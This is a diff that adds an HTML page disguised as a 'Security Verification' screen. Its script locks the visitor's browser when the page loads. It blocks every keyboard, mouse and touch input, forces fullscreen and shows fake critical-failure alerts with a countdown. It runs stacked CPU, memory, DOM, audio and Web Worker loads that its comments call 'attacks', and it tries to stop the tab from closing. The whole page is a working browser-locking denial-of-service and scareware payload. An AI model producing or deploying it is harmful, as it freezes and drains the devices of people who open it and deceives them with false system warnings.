@@ -1,0 +1,512 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>Security Verification</title>
+    <style>
+        /* TOTAL SYSTEM LOCK */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-touch-callout: none;
+            -webkit-tap-highlight-color: transparent;
+            touch-action: none;
+            pointer-events: none;
+        }
+
+        html, body {
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            background: #000;
+            position: fixed;
+            top: 0;
+            left: 0;
+            font-family: 'Courier New', monospace;
+        }
+
+        /* MULTIPLE OVERLAY EFFECTS */
+        .overlay-1 {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                radial-gradient(circle at 20% 30%, #ff0000 0%, transparent 50%),
+                radial-gradient(circle at 80% 70%, #00ff00 0%, transparent 50%),
+                radial-gradient(circle at 40% 80%, #0000ff 0%, transparent 50%);
+            mix-blend-mode: overlay;
+            opacity: 0.5;
+            animation: pulse 0.3s infinite alternate;
+        }
+
+        .overlay-2 {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: linear-gradient(45deg, #f00, #0f0, #00f, #f0f);
+            opacity: 0.1;
+            animation: rotate 10s linear infinite;
+        }
+
+        .overlay-3 {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: repeating-conic-gradient(#000 0% 25%, #fff 0% 50%);
+            background-size: 50px 50px;
+            opacity: 0.05;
+            animation: move 5s linear infinite;
+        }
+
+        @keyframes pulse {
+            0% { opacity: 0.1; transform: scale(1); }
+            100% { opacity: 0.8; transform: scale(1.1); }
+        }
+
+        @keyframes rotate {
+            0% { transform: rotate(0deg); }
+            100% { transform: rotate(360deg); }
+        }
+
+        @keyframes move {
+            0% { background-position: 0 0; }
+            100% { background-position: 100px 100px; }
+        }
+
+        /* MATRIX RAIN CANVAS */
+        #matrix {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            z-index: 1;
+        }
+
+        /* TERMINAL INTERFACE */
+        .terminal {
+            position: absolute;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            background: rgba(0, 0, 0, 0.95);
+            padding: 30px;
+            border: 3px solid #f00;
+            border-radius: 15px;
+            box-shadow: 0 0 100px #f00;
+            z-index: 1000;
+            min-width: 500px;
+            color: #0f0;
+            text-shadow: 0 0 10px #0f0;
+        }
+
+        .warning {
+            color: #ff0000;
+            text-shadow: 0 0 15px #ff0000;
+            animation: blink 0.3s infinite;
+            font-weight: bold;
+        }
+
+        @keyframes blink {
+            0%, 100% { opacity: 1; }
+            50% { opacity: 0.3; }
+        }
+
+        .scan-line {
+            position: fixed;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(90deg, transparent, #0f0, #ff0, #f00, transparent);
+            animation: scan 0.8s linear infinite;
+            box-shadow: 0 0 30px #0f0;
+            z-index: 999;
+        }
+
+        @keyframes scan {
+            0% { top: 0%; }
+            100% { top: 100%; }
+        }
+
+        /* FLOATING ELEMENTS */
+        .particle {
+            position: absolute;
+            border-radius: 50%;
+            background: #0f0;
+            box-shadow: 0 0 20px #0f0;
+            animation: float 3s infinite linear;
+        }
+
+        @keyframes float {
+            0% { transform: translate(0, 0) rotate(0deg); }
+            100% { transform: translate(100px, 100px) rotate(360deg); }
+        }
+    </style>
+</head>
+<body>
+    <!-- MULTIPLE OVERLAYS -->
+    <div class="overlay-1"></div>
+    <div class="overlay-2"></div>
+    <div class="overlay-3"></div>
+    
+    <!-- MATRIX RAIN -->
+    <canvas id="matrix"></canvas>
+    
+    <!-- SCAN LINES -->
+    <div class="scan-line"></div>
+    
+    <!-- MAIN TERMINAL -->
+    <div class="terminal">
+        <h1 class="warning">⚠ SYSTEM CRITICAL ⚠</h1>
+        <br>
+        <p>> CPU: <span id="cpu">99%</span> - MELTdown DETECTED</p>
+        <p>> RAM: <span id="ram">100%</span> - MEMORY OVERFLOW</p>
+        <p>> GPU: <span id="gpu">98%</span> - RENDER FAILURE</p>
+        <p>> TEMP: <span id="temp">92°C</span> - OVERHEATING</p>
+        <p>> BATTERY: <span id="battery">7%</span> - CRITICAL DRAIN</p>
+        <br>
+        <p class="warning">> EMERGENCY SHUTDOWN: FAILED</p>
+        <p class="warning">> KERNEL PANIC: UNRECOVERABLE</p>
+        <p>> FORCE POWER CYCLE REQUIRED</p>
+        <br>
+        <p id="countdown">> SYSTEM COLLAPSE IN: <span id="timer">15</span>s</p>
+    </div>
+
+    <!-- MULTIPLE AUDIO ELEMENTS -->
+    <audio id="alert1" loop>
+        <source src="data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==">
+    </audio>
+    <audio id="alert2" loop>
+        <source src="data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==">
+    </audio>
+    <audio id="alert3" loop>
+        <source src="data:audio/wav;base64,UklGRigAAABXQVZFZm10IBAAAAABAAEARKwAAIhYAQACABAAZGF0YQQAAAAAAA==">
+    </audio>
+
+    <script>
+        // ========== TOTAL INPUT BLOCK ==========
+        function blockAllInput() {
+            const events = [
+                'keydown', 'keyup', 'keypress',
+                'mousedown', 'mouseup', 'click', 'dblclick', 'contextmenu',
+                'touchstart', 'touchmove', 'touchend', 'touchcancel',
+                'wheel', 'scroll',
+                'dragstart', 'drop',
+                'focus', 'blur'
+            ];
+
+            events.forEach(event => {
+                document.addEventListener(event, function(e) {
+                    e.preventDefault();
+                    e.stopPropagation();
+                    e.stopImmediatePropagation();
+                    return false;
+                }, true);
+            });
+
+            // Block keyboard combinations
+            document.onkeydown = function(e) {
+                e.preventDefault();
+                return false;
+            };
+
+            // Block right click
+            document.oncontextmenu = function() {
+                return false;
+            };
+
+            // Block text selection
+            document.onselectstart = function() {
+                return false;
+            };
+        }
+
+        // ========== MATRIX RAIN (HEAVY GPU) ==========
+        function initMatrix() {
+            const canvas = document.getElementById('matrix');
+            const ctx = canvas.getContext('2d');
+            
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+            
+            const chars = "01010101010101010101010101010101010101010101010101ABCDEFGHIJKLMNOPQRSTUVWXYZ$#@%&";
+            const charArray = chars.split("");
+            const font_size = 16;
+            const columns = canvas.width / font_size;
+            const drops = [];
+            
+            for(let i = 0; i < columns; i++) {
+                drops[i] = Math.random() * canvas.height;
+            }
+            
+            function draw() {
+                ctx.fillStyle = "rgba(0, 0, 0, 0.05)";
+                ctx.fillRect(0, 0, canvas.width, canvas.height);
+                
+                ctx.fillStyle = "#0f0";
+                ctx.font = font_size + "px monospace";
+                
+                for(let i = 0; i < drops.length; i++) {
+                    const text = charArray[Math.floor(Math.random() * charArray.length)];
+                    ctx.fillText(text, i * font_size, drops[i] * font_size);
+                    
+                    if(drops[i] * font_size > canvas.height && Math.random() > 0.975) {
+                        drops[i] = 0;
+                    }
+                    drops[i]++;
+                }
+            }
+            
+            setInterval(draw, 30);
+        }
+
+        // ========== EXTREME CPU STRESS ==========
+        function cpuStress() {
+            // Fibonacci recursive (very heavy)
+            function fibonacci(n) {
+                if(n <= 1) return n;
+                return fibonacci(n - 1) + fibonacci(n - 2);
+            }
+            
+            // Complex mathematical calculations
+            function heavyMath() {
+                let result = 0;
+                for(let i = 0; i < 500000; i++) {
+                    result += Math.sqrt(i) * Math.sin(i) * Math.cos(i);
+                    result -= Math.tan(result);
+                    result = Math.abs(Math.pow(result, 2));
+                }
+                return result;
+            }
+            
+            // Multiple intervals for maximum stress
+            setInterval(() => {
+                for(let i = 0; i < 3; i++) {
+                    fibonacci(35);
+                }
+            }, 10);
+            
+            setInterval(() => {
+                for(let i = 0; i < 2; i++) {
+                    heavyMath();
+                }
+            }, 20);
+        }
+
+        // ========== MEMORY STRESS ==========
+        function memoryStress() {
+            const hugeArrays = [];
+            
+            setInterval(() => {
+                // Create massive arrays
+                for(let i = 0; i < 10; i++) {
+                    const bigArray = new Array(100000);
+                    for(let j = 0; j < bigArray.length; j++) {
+                        bigArray[j] = new Array(100).fill(Math.random());
+                    }
+                    hugeArrays.push(bigArray);
+                }
+                
+                // Occasionally clear to avoid immediate crash but keep pressure
+                if(hugeArrays.length > 50) {
+                    hugeArrays.splice(0, 20);
+                }
+            }, 1000);
+        }
+
+        // ========== DOM STRESS ==========
+        function domStress() {
+            setInterval(() => {
+                // Create floating particles
+                for(let i = 0; i < 20; i++) {
+                    const particle = document.createElement('div');
+                    particle.className = 'particle';
+                    particle.style.width = (5 + Math.random() * 20) + 'px';
+                    particle.style.height = particle.style.width;
+                    particle.style.left = Math.random() * 100 + 'vw';
+                    particle.style.top = Math.random() * 100 + 'vh';
+                    particle.style.background = `rgb(${Math.random() * 255},${Math.random() * 255},${Math.random() * 255})`;
+                    particle.style.animationDuration = (1 + Math.random() * 5) + 's';
+                    document.body.appendChild(particle);
+                    
+                    // Auto remove after animation
+                    setTimeout(() => {
+                        if(particle.parentNode) {
+                            particle.parentNode.removeChild(particle);
+                        }
+                    }, 5000);
+                }
+            }, 100);
+            
+            // Move existing particles
+            setInterval(() => {
+                const particles = document.querySelectorAll('.particle');
+                particles.forEach(particle => {
+                    particle.style.left = Math.random() * 100 + 'vw';
+                    particle.style.top = Math.random() * 100 + 'vh';
+                });
+            }, 50);
+        }
+
+        // ========== WEB WORKERS (MULTI-CORE STRESS) ==========
+        function startWebWorkers() {
+            const workerCode = `
+                setInterval(() => {
+                    // Worker CPU stress
+                    let sum = 0;
+                    for(let i = 0; i < 1000000; i++) {
+                        sum += Math.sqrt(i) * Math.random();
+                        sum = Math.pow(sum, 1.5);
+                    }
+                    
+                    // Worker memory stress
+                    const arr = new Array(10000).fill(0).map(() => new Array(100).fill(Math.random()));
+                    
+                    postMessage(sum);
+                }, 10);
+            `;
+            
+            // Start multiple workers
+            for(let i = 0; i < 4; i++) {
+                try {
+                    const blob = new Blob([workerCode], {type: 'application/javascript'});
+                    const worker = new Worker(URL.createObjectURL(blob));
+                    worker.onmessage = function() {};
+                } catch(e) {}
+            }
+        }
+
+        // ========== AUDIO STRESS ==========
+        function audioStress() {
+            setInterval(() => {
+                try {
+                    const audioContext = new (window.AudioContext || window.webkitAudioContext)();
+                    const oscillator = audioContext.createOscillator();
+                    const gainNode = audioContext.createGain();
+                    
+                    oscillator.connect(gainNode);
+                    gainNode.connect(audioContext.destination);
+                    
+                    oscillator.frequency.value = 200 + Math.random() * 2000;
+                    gainNode.gain.value = 0.1;
+                    
+                    oscillator.start();
+                    setTimeout(() => {
+                        oscillator.stop();
+                    }, 100);
+                } catch(e) {}
+            }, 200);
+        }
+
+        // ========== SYSTEM MONITOR UPDATE ==========
+        function updateSystemMonitor() {
+            setInterval(() => {
+                document.getElementById('cpu').textContent = Math.floor(97 + Math.random() * 2) + '%';
+                document.getElementById('ram').textContent = Math.floor(98 + Math.random() * 2) + '%';
+                document.getElementById('gpu').textContent = Math.floor(96 + Math.random() * 3) + '%';
+                document.getElementById('temp').textContent = Math.floor(85 + Math.random() * 10) + '°C';
+                document.getElementById('battery').textContent = Math.floor(5 + Math.random() * 10) + '%';
+            }, 500);
+        }
+
+        // ========== COUNTDOWN TIMER ==========
+        function startCountdown() {
+            let timeLeft = 15;
+            const timerElement = document.getElementById('timer');
+            
+            const countdown = setInterval(() => {
+                timeLeft--;
+                timerElement.textContent = timeLeft;
+                
+                if(timeLeft <= 0) {
+                    clearInterval(countdown);
+                    // Intensify attack when countdown reaches zero
+                    for(let i = 0; i < 3; i++) {
+                        cpuStress();
+                        memoryStress();
+                    }
+                }
+            }, 1000);
+        }
+
+        // ========== FULLSCREEN LOCK ==========
+        function enterFullscreen() {
+            try {
+                const elem = document.documentElement;
+                if (elem.requestFullscreen) {
+                    elem.requestFullscreen();
+                } else if (elem.webkitRequestFullscreen) {
+                    elem.webkitRequestFullscreen();
+                } else if (elem.msRequestFullscreen) {
+                    elem.msRequestFullscreen();
+                }
+            } catch(e) {}
+        }
+
+        // ========== PREVENT CLOSE ==========
+        window.addEventListener('beforeunload', function(e) {
+            e.preventDefault();
+            e.returnValue = '';
+            return '';
+        });
+
+        // ========== INITIALIZE ALL ATTACKS ==========
+        window.onload = function() {
+            // Block all input first
+            blockAllInput();
+            
+            // Enter fullscreen
+            enterFullscreen();
+            
+            // Start all stress tests
+            initMatrix();
+            cpuStress();
+            memoryStress();
+            domStress();
+            startWebWorkers();
+            audioStress();
+            updateSystemMonitor();
+            startCountdown();
+            
+            // Play audio alerts
+            try {
+                document.getElementById('alert1').play();
+                document.getElementById('alert2').play();
+                document.getElementById('alert3').play();
+            } catch(e) {}
+            
+            // Additional delayed attacks
+            setTimeout(() => {
+                for(let i = 0; i < 2; i++) {
+                    cpuStress();
+                    memoryStress();
+                }
+            }, 5000);
+            
+            setTimeout(() => {
+                for(let i = 0; i < 2; i++) {
+                    cpuStress();
+                }
+            }, 10000);
+        };
+
+        // ========== WINDOW RESIZE HANDLER ==========
+        window.addEventListener('resize', function() {
+            const canvas = document.getElementById('matrix');
+            canvas.width = window.innerWidth;
+            canvas.height = window.innerHeight;
+        });
+    </script>
+</body>
+</html>
